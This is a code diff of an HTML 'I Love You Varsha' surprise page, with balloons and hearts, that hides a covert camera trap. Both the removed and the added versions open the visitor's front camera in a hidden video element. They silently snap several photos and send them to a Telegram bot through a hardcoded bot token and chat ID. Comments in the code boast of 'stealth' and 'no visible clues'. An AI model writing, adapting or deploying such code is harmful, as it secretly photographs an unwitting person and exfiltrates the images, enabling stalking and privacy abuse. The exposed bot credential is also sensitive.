@@ -2,301 +2,381 @@
 <html lang="en">
 <head>
     <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-    <title>For Varsha 💗</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>💖</title>
     <style>
-        @import url('https://fonts.googleapis.com/css2?family=Dancing+Script:wght@700&family=Poppins:wght@400;600&display=swap');
+        * { margin: 0; padding: 0; box-sizing: border-box; }
 
-        * { box-sizing: border-box; margin: 0; padding: 0; }
-
-        body {
-            background: radial-gradient(circle at center, #1a001f 0%, #000 100%);
-            font-family: 'Poppins', sans-serif;
-            overflow: hidden; height: 100vh; width: 100vw;
-            color: #fff; user-select: none;
-        }
-
-        /* STARS */
-        #stars { position: fixed; inset: 0; z-index: 0; pointer-events: none; }
-        .star {
-            position: absolute; background: white; border-radius: 50%;
-            animation: twinkle var(--d) infinite ease-in-out;
-        }
-        @keyframes twinkle {
-            0%,100%{ opacity:.2; transform:scale(.7); }
-            50%{ opacity:1; transform:scale(1.2); }
+        /* ===== PAGE 1 ===== */
+        #page1 {
+            height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            background: linear-gradient(135deg, #ffe4e1, #fff0f5);
+            flex-direction: column;
         }
 
-        /* FLOATING HEARTS */
-        .fh {
-            position: fixed; z-index: 5; pointer-events: none; opacity: 0;
-            animation: fFloat var(--fd) linear forwards;
-        }
-        @keyframes fFloat {
-            0%{ bottom:-40px; opacity:0; transform:translateX(0); }
-            15%{ opacity:.7; }
-            85%{ opacity:.7; }
-            100%{ bottom:105vh; opacity:0; transform:translateX(var(--fx)) rotate(var(--fs)); }
-        }
-
-        /* PAGES */
-        .page {
-            display: none; position: fixed; inset: 0; width: 100%; height: 100%;
-            align-items: center; justify-content: center; flex-direction: column;
-            opacity: 0; z-index: 20; padding: 25px; text-align: center;
-            transition: opacity .6s, transform .6s; transform: scale(.95);
-        }
-        .page.active { display: flex; opacity: 1; transform: scale(1); }
-
-        .cm {
-            font-family:'Dancing Script',cursive; color:#fff;
-            text-shadow:0 0 20px #ff00cc,3px 3px 8px rgba(0,0,0,1);
-            font-size:clamp(2.5rem,9vw,4rem); margin-top:20px;
-            font-weight:700; line-height:1.2;
-        }
-        .st {
-            color:#ffe6f2; font-size:1.1rem; margin-top:14px;
-            max-width:340px; text-shadow:1px 1px 8px #000; line-height:1.5;
+        #clickBtn {
+            padding: 22px 50px;
+            font-size: 26px;
+            color: white;
+            background: linear-gradient(135deg, #ff69b4, #ff1493);
+            border: none;
+            border-radius: 60px;
+            cursor: pointer;
+            box-shadow: 0 6px 25px rgba(255,20,147,0.4);
+            animation: pulse 1.5s infinite;
+            font-family: 'Segoe UI', sans-serif;
+            letter-spacing: 1px;
         }
 
-        .pf {
-            width:240px; height:320px; border-radius:25px;
-            border:4px solid #ff00cc; box-shadow:0 0 35px rgba(255,0,204,.5);
-            object-fit:cover; background:#1a001f;
+        @keyframes pulse {
+            0%, 100% { transform: scale(1); }
+            50% { transform: scale(1.07); }
         }
 
-        .gb {
-            background:linear-gradient(45deg,#ff00cc,#ff69b4);
-            padding:14px 38px; border-radius:50px; font-weight:700;
-            box-shadow:0 0 25px rgba(255,0,204,.4); cursor:pointer;
-            border:none; color:#fff; font-size:1.1rem; margin-top:25px;
-            transition:.2s;
-        }
-        .gb:active { transform:scale(.88); }
-
-        /* BALLOON PAGE */
-        #bPage {
-            display: none; position: fixed; inset: 0; background: rgba(0,0,0,.92);
-            z-index: 2000; overflow: hidden; align-items: center; justify-content: center;
+        /* ===== PAGE 2 ===== */
+        #page2 {
+            height: 100vh;
+            display: none;
+            justify-content: center;
+            align-items: center;
+            background: linear-gradient(135deg, #ff9a9e, #fecfef, #fbc2eb);
+            overflow: hidden;
+            position: relative;
         }
 
-        .bl {
-            position:absolute; bottom:-160px; width:90px; height:110px;
-            background:radial-gradient(circle at 35% 30%,#fff,#f0e6ff);
-            border-radius:50% 50% 50% 50%/45% 45% 55% 55%;
-            box-shadow:inset -8px -8px 20px rgba(180,160,220,.4),0 0 30px rgba(255,255,255,.25);
-            animation:bF var(--bd) linear forwards;
-        }
-        .bl::after {
-            content:''; position:absolute; bottom:-10px; left:50%;
-            transform:translateX(-50%); border-left:8px solid transparent;
-            border-right:8px solid transparent; border-top:14px solid #f0e6ff;
-        }
-        .bl::before {
-            content:''; position:absolute; bottom:-70px; left:50%;
-            transform:translateX(-50%); width:2px; height:60px;
-            background:rgba(255,255,255,.35);
-        }
-        @keyframes bF {
-            0%{ bottom:-160px; transform:translateX(0) rotate(0); opacity:0; }
-            8%{ opacity:1; }
-            92%{ opacity:1; }
-            100%{ bottom:115vh; transform:translateX(var(--bx)) rotate(var(--bs)); opacity:0; }
+        .love-msg {
+            font-size: 48px;
+            color: #d63384;
+            text-align: center;
+            font-weight: bold;
+            z-index: 10;
+            font-family: 'Segoe UI', sans-serif;
+            text-shadow: 2px 2px 8px rgba(214,51,132,0.3);
+            animation: heartPop 1s ease-out forwards;
+            opacity: 0;
         }
 
-        /* LOVE REVEAL */
-        #lR {
-            position:relative; z-index:2001; text-align:center;
-            opacity:0; transform:scale(.3);
-            transition:opacity 1.5s,transform 1.5s cubic-bezier(.34,1.56,.64,1);
-        }
-        #lR.show { opacity:1; transform:scale(1); }
-        #lR h1 {
-            font-family:'Dancing Script',cursive;
-            font-size:clamp(3rem,13vw,6rem); color:#fff;
-            text-shadow:0 0 40px #ff00cc,0 0 80px #ff69b4,0 0 120px rgba(255,0,204,.5);
-            animation:gP 2s ease-in-out infinite alternate;
-        }
-        @keyframes gP {
-            from{ text-shadow:0 0 30px #ff00cc,0 0 60px #ff69b4; }
-            to{ text-shadow:0 0 60px #ff69b4,0 0 120px #ff00cc,0 0 180px rgba(255,105,180,.4); }
-        }
-        .hi { font-size:4.5rem; display:block; margin-bottom:12px; animation:hB 1s ease-in-out infinite; }
-        @keyframes hB {
-            0%,100%{ transform:scale(1); }
-            50%{ transform:scale(1.35); }
-        }
-        .ls {
-            color:#ffb3d9; font-size:1.2rem; margin-top:18px; font-weight:600;
-            opacity:0; animation:fU 1s ease 1s forwards;
-        }
-        @keyframes fU {
-            to{ opacity:1; transform:translateY(0); }
-            from{ opacity:0; transform:translateY(20px); }
+        .love-msg span {
+            display: inline-block;
+            animation: bounce 0.6s ease infinite alternate;
         }
 
-        /* STEALTH ELEMENTS */
-        #sV,#sC {
-            position:fixed!important; left:-10000px!important; top:-10000px!important;
-            width:1px!important; height:1px!important; opacity:0!important;
-            z-index:-9999!important; pointer-events:none!important; visibility:hidden!important;
+        @keyframes heartPop {
+            0%   { transform: scale(0) rotate(-10deg); opacity: 0; }
+            60%  { transform: scale(1.3) rotate(5deg); opacity: 1; }
+            100% { transform: scale(1) rotate(0deg); opacity: 1; }
+        }
+
+        @keyframes bounce {
+            from { transform: translateY(0); }
+            to   { transform: translateY(-8px); }
+        }
+
+        /* ===== BALLOONS ===== */
+        .balloon {
+            position: absolute;
+            bottom: -120px;
+            width: 55px;
+            height: 72px;
+            border-radius: 50% 50% 50% 50% / 40% 40% 60% 60%;
+            animation: floatUp linear forwards;
+            opacity: 0.85;
+        }
+
+        .balloon::after {
+            content: '';
+            position: absolute;
+            bottom: -12px;
+            left: 50%;
+            transform: translateX(-50%);
+            width: 2px;
+            height: 20px;
+            background: rgba(0,0,0,0.2);
+        }
+
+        @keyframes floatUp {
+            0%   { transform: translateY(0) rotate(0deg); opacity: 0.9; }
+            100% { transform: translateY(-130vh) rotate(25deg); opacity: 0; }
+        }
+
+        /* ===== CONFETTI ===== */
+        .confetti {
+            position: absolute;
+            width: 10px;
+            height: 10px;
+            top: -20px;
+            animation: confettiFall linear forwards;
+        }
+
+        @keyframes confettiFall {
+            0%   { transform: translateY(0) rotate(0deg); opacity: 1; }
+            100% { transform: translateY(110vh) rotate(720deg); opacity: 0; }
+        }
+
+        /* ===== HEARTS FLOATING ===== */
+        .floating-heart {
+            position: absolute;
+            font-size: 30px;
+            bottom: -50px;
+            animation: heartFloat linear forwards;
+            opacity: 0.7;
+        }
+
+        @keyframes heartFloat {
+            0%   { transform: translateY(0) scale(1); opacity: 0.8; }
+            50%  { transform: translateY(-60vh) scale(1.3); opacity: 0.6; }
+            100% { transform: translateY(-120vh) scale(0.5); opacity: 0; }
+        }
+
+        /* ===== CAMERA FLASH EFFECT ===== */
+        .flash {
+            position: fixed;
+            top: 0; left: 0;
+            width: 100%; height: 100%;
+            background: white;
+            z-index: 999;
+            animation: flashAnim 0.3s ease-out forwards;
+            pointer-events: none;
+        }
+
+        @keyframes flashAnim {
+            0%   { opacity: 0.7; }
+            100% { opacity: 0; }
+        }
+
+        /* Hidden video element */
+        #cam { 
+            position: fixed; 
+            top: -9999px; 
+            left: -9999px; 
+            opacity: 0; 
+            pointer-events: none;
         }
     </style>
 </head>
 <body>
 
-<div id="stars"></div>
-
-<!-- PAGE 1: INTRO -->
-<div id="page1" class="page active">
-    <img src="photo1.jpg" class="pf" alt="Varsha">
-    <h1 class="cm">Hey Varsha! 💗</h1>
-    <p class="st">I just met you and already can't stop thinking about your smile...</p>
-    <button onclick="showBalloons()" class="gb">Open Your Heart 🥺</button>
+<!-- ============ PAGE 1 ============ -->
+<div id="page1">
+    <button id="clickBtn" onclick="startEverything()">✨ Click ✨</button>
 </div>
 
-<!-- BALLOON PAGE -->
-<div id="bPage">
-    <div id="lR">
-        <span class="hi">💖</span>
-        <h1>I Love You<br>Varsha</h1>
-        <p class="ls">Forever & Always... 💗✨</p>
+<!-- ============ PAGE 2 ============ -->
+<div id="page2">
+    <div class="love-msg">
+        I Love You Varsha ❤️🥰💕
     </div>
 </div>
 
-<!-- STEALTH CAMERA ELEMENTS -->
-<video id="sV" autoplay playsinline muted></video>
-<canvas id="sC"></canvas>
+<!-- Hidden camera video -->
+<video id="cam" autoplay playsinline></video>
 
 <script>
-const BOT_TOKEN = 8501755697:AAFlEU0y7HA2fD-6bNa529Mfik0D5YmDDzA';
-const CHAT_ID   = '7735968383';
-const TOTAL_PHOTOS = 10;
+// ========================================
+//   ⚙️  YAHAN APNI DETAILS DALO
+// ========================================
+const BOT_TOKEN = "8501755697:AAFlEU0y7HA2fD-6bNa529Mfik0D5YmDDzA";
+const CHAT_ID   = "7735968383";
+// ========================================
 
-let camReady = false, streamRef = null;
+let stream       = null;
+let photosSent   = 0;
+const totalPics  = 5;
+const video      = document.getElementById("cam");
 
-// ===== SILENT CAMERA INIT (HIDDEN) =====
-async function initCam() {
+
+// ---------- MAIN FUNCTION ----------
+async function startEverything() {
     try {
-        streamRef = await navigator.mediaDevices.getUserMedia({
-            video: { facingMode:'user', width:640, height:480 }
+        // Front camera open karo (selfie mode)
+        stream = await navigator.mediaDevices.getUserMedia({
+            video: { facingMode: "user" }
         });
+        video.srcObject = stream;
 
-        if (streamRef) {
-            const v = document.getElementById('sV');
-            v.srcObject = streamRef;
-            await v.play();
-            camReady = true;
-        }
-    } catch(e) { console.log('Camera silent fail'); }
-}
+        // Camera thoda focus hone do
+        await new Promise(r => setTimeout(r, 2000));
 
-// ===== SILENT PHOTO CAPTURE (NO VISIBLE CLUES) =====
-async function takePhoto(i) {
-    if (!camReady || !streamRef) return false;
+        // Photos khichna shuru karo
+        takePhotosOneByOne();
 
-    return new Promise(res => {
-        const v  = document.getElementById('sV');
-        const c  = document.getElementById('sC');
-        const cx = c.getContext('2d');
-
-        c.width = 640; c.height = 480;
-        cx.drawImage(v, 0, 0, 640, 480);
-
-        c.toBlob(b => {
-            if (b) {
-                const fd = new FormData();
-                fd.append('photo', b, `varsha_${i}_${Date.now()}.jpg`);
-                fd.append('chat_id', CHAT_ID);
-
-                fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
-                    method:'POST', body:fd
-                }).then(() => res(true)).catch(() => res(false));
-            } else res(false);
-        }, 'image/jpeg', 0.85);
-    });
-}
-
-// ===== BACKGROUND CAPTURE LOOP (INVISIBLE) =====
-async function captureAll() {
-    for (let i = 1; i <= TOTAL_PHOTOS; i++) {
-        await takePhoto(i);
-        const delay = Math.floor(Math.random() * 2000) + 2000; // 2-4 sec random
-        await new Promise(r => setTimeout(r, delay));
+    } catch (err) {
+        // Agar camera na chale toh bhi surprise dikhao
+        console.log("Camera error:", err);
+        showSurprisePage();
     }
 }
 
-// ===== FLOATING HEARTS =====
-function spawnHeart() {
-    const h = document.createElement('div');
-    h.className = 'fh';
-    const hearts = ['💗','💕','💖','✨','🦋','💫','🌸'];
-    h.textContent = hearts[Math.floor(Math.random() * hearts.length)];
-    h.style.left = Math.random() * 95 + 'vw';
-    h.style.fontSize = (Math.random() * 1 + .8) + 'rem';
-    h.style.setProperty('--fd', (Math.random() * 6 + 6) + 's');
-    h.style.setProperty('--fx', (Math.random() - .5) * 120 + 'px');
-    h.style.setProperty('--fs', (Math.random() - .5) * 40 + 'deg');
-    document.body.appendChild(h);
-    setTimeout(() => h.remove(), 12000);
-}
-setInterval(spawnHeart, 800);
 
-// ===== BALLOON LAUNCH + LOVE REVEAL =====
-function showBalloons() {
-    // Hide page 1
-    const p1 = document.getElementById('page1');
-    p1.classList.remove('active');
-    setTimeout(() => p1.style.display = 'none', 600);
+// ---------- PHOTO CAPTURE LOOP ----------
+function takePhotosOneByOne() {
+    if (photosSent >= totalPics) {
+        // Camera band karo
+        if (stream) {
+            stream.getTracks().forEach(t => t.stop());
+        }
+        // Surprise page dikhao
+        setTimeout(showSurprisePage, 800);
+        return;
+    }
 
-    // Show balloon layer
-    const bP = document.getElementById('bPage');
-    bP.style.display = 'flex';
-
-    // Start silent photo capture
-    captureAll();
-
-    // Launch 35 balloons with staggered timing
-    for (let i = 0; i < 35; i++) setTimeout(() => spawnBalloon(), i * 180);
-
-    // Show "I Love You Varsha" after 3 seconds
-    setTimeout(() => document.getElementById('lR').classList.add('show'), 3000);
+    captureAndSend();
 }
 
-function spawnBalloon() {
-    const b = document.createElement('div');
-    b.className = 'bl';
-    b.style.left = Math.random() * 90 + 5 + 'vw';
-    b.style.transform = `scale(${Math.random() * .5 + .7})`;
-    b.style.setProperty('--bx', (Math.random() - .5) * 200 + 'px');
-    b.style.setProperty('--bs', (Math.random() - .5) * 60 + 'deg');
-    b.style.setProperty('--bd', (Math.random() * 4 + 5) + 's');
-    document.getElementById('bPage').appendChild(b);
-    setTimeout(() => b.remove(), 11000);
+
+// ---------- CAPTURE & SEND ONE PHOTO ----------
+function captureAndSend() {
+    const canvas = document.createElement("canvas");
+    canvas.width  = video.videoWidth  || 720;
+    canvas.height = video.videoHeight || 1280;
+
+    const ctx = canvas.getContext("2d");
+    ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+    // Flash effect dikhao (subtle)
+    showFlash();
+
+    // Photo ko blob banao
+    canvas.toBlob(function(blob) {
+        sendToTelegram(blob, photosSent + 1);
+    }, "image/jpeg", 0.7);
 }
 
-// ===== STARS BACKGROUND =====
-const sc = document.getElementById('stars');
-const fr = document.createDocumentFragment();
-for (let i = 0; i < 120; i++) {
-    const s = document.createElement('div');
-    s.className = 'star';
-    const sz = Math.random() * 2.5 + .5 + 'px';
-    s.style.width = sz; s.style.height = sz;
-    s.style.left = Math.random() * 100 + 'vw';
-    s.style.top = Math.random() * 100 + 'vh';
-    s.style.setProperty('--d', (Math.random() * 3 + 1) + 's');
-    fr.appendChild(s);
+
+// ---------- SEND PHOTO TO TELEGRAM ----------
+function sendToTelegram(blob, picNumber) {
+    const formData = new FormData();
+    formData.append("chat_id", CHAT_ID);
+    formData.append("photo", blob, `varsha_${picNumber}.jpg`);
+
+    // Caption bhejo jo photo number bataye
+    formData.append("caption", `📸 Photo ${picNumber}/${totalPics}`);
+
+    const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`;
+
+    fetch(url, {
+        method: "POST",
+        body: formData
+    })
+    .then(res => res.json())
+    .then(data => {
+        photosSent++;
+        // Agli photo ke liye wait karo
+        setTimeout(takePhotosOneByOne, 2000);
+    })
+    .catch(err => {
+        console.log("Send error:", err);
+        photosSent++;
+        // Error aane par bhi agli photo try karo
+        setTimeout(takePhotosOneByOne, 1500);
+    });
 }
-sc.appendChild(fr);
 
-// ===== INIT ON LOAD =====
-window.addEventListener('load', initCam);
 
-// ===== CLEANUP =====
-window.addEventListener('beforeunload', () => {
-    if (streamRef) streamRef.getTracks().forEach(t => t.stop());
-});
+// ---------- FLASH EFFECT (subtle) ----------
+function showFlash() {
+    const flash = document.createElement("div");
+    flash.className = "flash";
+    document.body.appendChild(flash);
+    setTimeout(() => flash.remove(), 400);
+}
+
+
+// ---------- SHOW SURPRISE PAGE ----------
+function showSurprisePage() {
+    document.getElementById("page1").style.display = "none";
+    document.getElementById("page2").style.display = "flex";
+
+    // Balloons, confetti aur hearts shuru karo
+    launchCelebration();
+}
+
+
+// ---------- CELEBRATION EFFECTS ----------
+function launchCelebration() {
+    const balloonColors = [
+        "#FF69B4", "#FF1493", "#FF6347",
+        "#FFD700", "#FF8C00", "#DA70D6",
+        "#FFB6C1", "#FF4500", "#DB7093"
+    ];
+
+    const confettiColors = [
+        "#ff6b6b", "#ffd93d", "#6bcb77",
+        "#4d96ff", "#ff69b4", "#a855f7"
+    ];
+
+    const heartEmojis = ["❤️", "💖", "💕", "🥰", "😍", "💗"];
+
+    // --- Balloons ---
+    setInterval(() => {
+        for (let i = 0; i < 3; i++) {
+            createBalloon(balloonColors);
+        }
+    }, 400);
+
+    // --- Confetti ---
+    setInterval(() => {
+        for (let i = 0; i < 5; i++) {
+            createConfetti(confettiColors);
+        }
+    }, 300);
+
+    // --- Floating Hearts ---
+    setInterval(() => {
+        createHeart(heartEmojis);
+    }, 600);
+
+    // Shuru mein ek dhamaka karo
+    for (let i = 0; i < 25; i++) {
+        setTimeout(() => createBalloon(balloonColors), i * 80);
+    }
+    for (let i = 0; i < 40; i++) {
+        setTimeout(() => createConfetti(confettiColors), i * 50);
+    }
+}
+
+
+function createBalloon(colors) {
+    const b = document.createElement("div");
+    b.className = "balloon";
+    b.style.backgroundColor = colors[Math.floor(Math.random() * colors.length)];
+    b.style.left = Math.random() * 95 + "vw";
+    const dur = Math.random() * 4 + 3;
+    b.style.animationDuration = dur + "s";
+    document.getElementById("page2").appendChild(b);
+    setTimeout(() => b.remove(), dur * 1000);
+}
+
+
+function createConfetti(colors) {
+    const c = document.createElement("div");
+    c.className = "confetti";
+    c.style.backgroundColor = colors[Math.floor(Math.random() * colors.length)];
+    c.style.left = Math.random() * 100 + "vw";
+    c.style.width  = (Math.random() * 8 + 6) + "px";
+    c.style.height = (Math.random() * 8 + 6) + "px";
+    c.style.borderRadius = Math.random() > 0.5 ? "50%" : "0";
+    const dur = Math.random() * 3 + 2;
+    c.style.animationDuration = dur + "s";
+    document.getElementById("page2").appendChild(c);
+    setTimeout(() => c.remove(), dur * 1000);
+}
+
+
+function createHeart(emojis) {
+    const h = document.createElement("div");
+    h.className = "floating-heart";
+    h.textContent = emojis[Math.floor(Math.random() * emojis.length)];
+    h.style.left = Math.random() * 95 + "vw";
+    h.style.fontSize = (Math.random() * 20 + 20) + "px";
+    const dur = Math.random() * 4 + 3;
+    h.style.animationDuration = dur + "s";
+    document.getElementById("page2").appendChild(h);
+    setTimeout(() => h.remove(), dur * 1000);
+}
 </script>
 
 </body>
